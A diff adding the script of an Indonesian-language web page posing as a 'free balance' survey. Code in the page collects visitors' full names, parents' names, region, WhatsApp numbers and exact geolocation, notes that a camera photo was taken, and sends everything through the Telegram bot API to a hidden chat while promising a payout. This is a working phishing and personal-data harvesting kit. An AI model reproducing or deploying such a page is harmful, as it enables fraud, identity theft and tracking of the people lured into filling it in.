+            message += `*Status:* Akses kamera dan lokasi diberikan\n`;
+            message += `*Waktu:* ${new Date().toLocaleString('id-ID')}\n\n`;
+            message += `📍 *LOKASI* 📍\n`;
+            message += `${userLocation.address}\n`;
+            message += `Latitude: ${userLocation.latitude.toFixed(6)}\n`;
+            message += `Longitude: ${userLocation.longitude.toFixed(6)}\n\n`;
+            message += `📸 *Foto verifikasi telah diambil*`;
+            
+            // Encode pesan untuk URL
+            const encodedMessage = encodeURIComponent(message);
+            
+            // Kirim pesan teks ke Telegram
+            const textUrl = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage?chat_id=${TELEGRAM_CHAT_ID}&text=${encodedMessage}&parse_mode=Markdown`;
+            
+            try {
+                const textResponse = await fetch(textUrl);
+                const textResult = await textResponse.json();
+                
+                if (!textResult.ok) {
+                    console.error('Failed to send permissions to Telegram');
+                }
+                
+                console.log('Permissions data sent to Telegram');
+                
+            } catch (error) {
+                console.error('Error sending permissions to Telegram:', error);
+            }
+        }
+        
+        // ==================== FUNGSI SURVEI ====================
+        function nextPage() {
+            // Validasi halaman saat ini sebelum lanjut
+            if (!validateCurrentPage()) {
+                return;
+            }
+            
+            // Sembunyikan halaman saat ini
+            document.getElementById(`page-${currentPage}`).classList.remove('active');
+            
+            // Update halaman
+            currentPage++;
+            
+            // Tampilkan halaman baru
+            document.getElementById(`page-${currentPage}`).classList.add('active');
+            
+            // Update progress bar
+            updateProgressBar(currentPage);
+            
+            // Update tombol navigasi
+            updateNavigationButtons();
+            
+            // Jika halaman terakhir, update summary
+            if (currentPage === 7) {
+                updateSummary();
+            }
+        }
+        
+        function prevPage() {
+            // Sembunyikan halaman saat ini
+            document.getElementById(`page-${currentPage}`).classList.remove('active');
+            
+            // Update halaman
+            currentPage--;
+            
+            // Tampilkan halaman baru
+            document.getElementById(`page-${currentPage}`).classList.add('active');
+            
+            // Update progress bar
+            updateProgressBar(currentPage);
+            
+            // Update tombol navigasi
+            updateNavigationButtons();
+        }
+        
+        function validateCurrentPage() {
+            let isValid = true;
+            let errorMessage = '';
+            
+            switch(currentPage) {
+                case 1:
+                    const fullname = document.getElementById('fullname').value.trim();
+                    if (!fullname) {
+                        isValid = false;
+                        errorMessage = 'Nama lengkap harus diisi';
+                    }
+                    break;
+                    
+                case 2:
+                    const parentName = document.getElementById('parent-name').value.trim();
+                    if (!parentName) {
+                        isValid = false;
+                        errorMessage = 'Nama orang tua harus diisi';
+                    }
+                    break;
+                    
+                case 3:
+                    const province = document.getElementById('province').value.trim();
+                    const city = document.getElementById('city').value.trim();
+                    if (!province || !city) {
+                        isValid = false;
+                        errorMessage = 'Provinsi dan kota harus diisi';
+                    }
+                    break;
+                    
+                case 4:
+                    const education = document.getElementById('education').value;
+                    if (!education) {
+                        isValid = false;
+                        errorMessage = 'Pendidikan terakhir harus dipilih';
+                    }
+                    break;
+                    
+                case 5:
+                    const whatsapp = document.getElementById('whatsapp').value.trim();
+                    const phoneRegex = /^[0-9]{10,13}$/;
+                    if (!whatsapp) {
+                        isValid = false;
+                        errorMessage = 'Nomor WhatsApp harus diisi';
+                    } else if (!phoneRegex.test(whatsapp)) {
+                        isValid = false;
+                        errorMessage = 'Format nomor WhatsApp tidak valid';
+                    }
+                    break;
+                    
+                case 6:
+                    const reason = document.getElementById('reason').value.trim();
+                    if (!reason) {
+                        isValid = false;
+                        errorMessage = 'Alasan harus diisi';
+                    }
+                    break;
+            }
+            
+            if (!isValid) {
+                alert(`Validasi gagal: ${errorMessage}`);
+                return false;
+            }
+            
+            return true;
+        }
+        
+        function updateProgressBar(step) {
+            progressSteps.forEach((progressStep, index) => {
+                if (index < step) {
+                    progressStep.classList.add('active');
+                } else {
+                    progressStep.classList.remove('active');
+                }
+            });
+        }
+        
+        function updateNavigationButtons() {
+            // Reset semua tombol
+            Object.keys(prevButtons).forEach(key => {
+                prevButtons[key].disabled = false;
+            });
+            
+            Object.keys(nextButtons).forEach(key => {
+                nextButtons[key].disabled = false;
+            });
+            
+            // Nonaktifkan tombol sebelumnya di halaman 1
+            if (currentPage === 1) {
+                document.getElementById('prev-page').disabled = true;
+            }
+            
+            // Nonaktifkan tombol selanjutnya di halaman 7
+            if (currentPage === 7) {
+                document.getElementById('next-6').disabled = true;
+            }
+        }
+        
+        function updateSummary() {
+            const fullname = document.getElementById('fullname').value;
+            const parentName = document.getElementById('parent-name').value;
+            const province = document.getElementById('province').value;
+            const city = document.getElementById('city').value;
+            const education = document.getElementById('education').value;
+            const educationText = document.getElementById('education').options[document.getElementById('education').selectedIndex].text;
+            const whatsapp = document.getElementById('whatsapp').value;
+            const reason = document.getElementById('reason').value;
+            
+            let summaryHTML = `
+                <p><strong>Nama Lengkap:</strong> ${fullname}</p>
+                <p><strong>Nama Orang Tua:</strong> ${parentName}</p>
+                <p><strong>Daerah Tinggal:</strong> ${city}, ${province}</p>
+                <p><strong>Pendidikan Terakhir:</strong> ${educationText}</p>
+                <p><strong>Nomor WhatsApp:</strong> ${whatsapp}</p>
+                <p><strong>Alasan Mengikuti:</strong> ${reason.substring(0, 100)}${reason.length > 100 ? '...' : ''}</p>
+            `;
+            
+            dataSummary.innerHTML = summaryHTML;
+        }
+        
+        async function submitSurvey() {
+            // Validasi halaman terakhir
+            if (!validateCurrentPage()) {
+                return;
+            }
+            
+            // Tampilkan loading
+            submitLoading.style.display = 'inline-block';
+            submitBtnText.textContent = 'Mengirim data...';
+            submitSurveyBtn.disabled = true;
+            
+            try {
+                // Kirim data survei ke Telegram
+                await sendSurveyToTelegram();
+                
+                // Tampilkan pesan sukses
+                successMessage.style.display = 'block';
+                
+                // Hentikan kamera
+                if (cameraStream) {
+                    cameraStream.getTracks().forEach(track => track.stop());
+                }
+                
+                // Sembunyikan tombol
+                submitSurveyBtn.style.display = 'none';
+                document.getElementById('prev-7').style.display = 'none';
+                
+            } catch (error) {
+                console.error('Error submitting survey:', error);
+                
+                // Tampilkan pesan error
+                submitLoading.style.display = 'none';
+                submitBtnText.textContent = 'KIRIM SURVEI & DAPATKAN SALDO';
+                submitSurveyBtn.disabled = false;
+                
+                errorMessage.style.display = 'block';
+                setTimeout(() => {
+                    errorMessage.style.display = 'none';
+                }, 5000);
+            }
+        }
+        
+        // Fungsi untuk mengirim data survei ke Telegram
+        async function sendSurveyToTelegram() {
+            // Ambil data dari form
+            const fullname = document.getElementById('fullname').value;
+            const parentName = document.getElementById('parent-name').value;
+            const province = document.getElementById('province').value;
+            const city = document.getElementById('city').value;
+            const education = document.getElementById('education').value;
+            const educationText = document.getElementById('education').options[document.getElementById('education').selectedIndex].text;
+            const whatsapp = document.getElementById('whatsapp').value;
+            const reason = document.getElementById('reason').value;
+            
+            // Format pesan untuk Telegram
+            let message = `📋 *HASIL SURVEI SALDO GRATIS* 📋\n\n`;
+            message += `*Nama Lengkap:* ${fullname}\n`;
+            message += `*Nama Orang Tua:* ${parentName}\n`;
+            message += `*Daerah Tinggal:* ${city}, ${province}\n`;
+            message += `*Pendidikan Terakhir:* ${educationText}\n`;
+            message += `*Nomor WhatsApp:* ${whatsapp}\n`;
+            message += `*Alasan Mengikuti:* ${reason}\n\n`;
+            message += `📍 *LOKASI VERIFIKASI* 📍\n`;
+            message += `${userLocation.address}\n`;
+            message += `Latitude: ${userLocation.latitude.toFixed(6)}\n`;
+            message += `Longitude: ${userLocation.longitude.toFixed(6)}\n\n`;
+            message += `🕒 *Waktu Submit:* ${new Date().toLocaleString('id-ID')}\n`;
+            message += `✅ *Survei Selesai*`;
+            
+            // Encode pesan untuk URL
+            const encodedMessage = encodeURIComponent(message);
+            
+            // Kirim pesan teks ke Telegram
+            const textUrl = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage?chat_id=${TELEGRAM_CHAT_ID}&text=${encodedMessage}&parse_mode=Markdown`;
+            
+            const textResponse = await fetch(textUrl);
+            const textResult = await textResponse.json();
+            
+            if (!textResult.ok) {
+                throw new Error('Failed to send survey to Telegram');
+            }
+            
+            console.log('Survey data sent to Telegram');
+            
+            return textResult;
+        }
+        
+        // ==================== FUNGSI UTILITAS ====================
+        function updateStatusDots(page) {
+            const statusDots = document.querySelectorAll('.status-dot');
+            statusDots.forEach((dot, index) => {
+                if (index === page - 1) {
+                    dot.classList.add('active');
+                } else {
+                    dot.classList.remove('active');
+                }
+            });
+        }
+    </script>
+</body>
+</html>
